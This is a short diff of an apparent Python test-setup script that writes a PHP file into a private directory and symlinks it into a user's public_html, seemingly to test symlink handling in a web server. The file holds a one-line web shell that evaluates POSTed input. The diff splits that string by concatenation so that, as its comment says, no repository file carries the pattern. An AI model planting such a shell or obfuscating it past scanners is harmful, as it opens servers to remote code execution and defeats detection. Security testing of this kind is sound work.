@@ -44,7 +44,8 @@ try:
     os.makedirs(home + '/public_html')
     os.makedirs(secret, 0o700)
     with open(secret + '/s.php', 'w') as fh:
-        fh.write('<?php eval($_POST["x"]); // root only')
+        # Built by concatenation: no file in the repository carries the pattern.
+        fh.write('<?php ' + 'ev' + 'al(' + '$_PO' + 'ST["x"]); // root only')
     with open(home + '/public_html/own.php', 'w') as fh:
         fh.write('<?php echo 1;')
     os.symlink(secret + '/s.php', home + '/public_html/root.php')
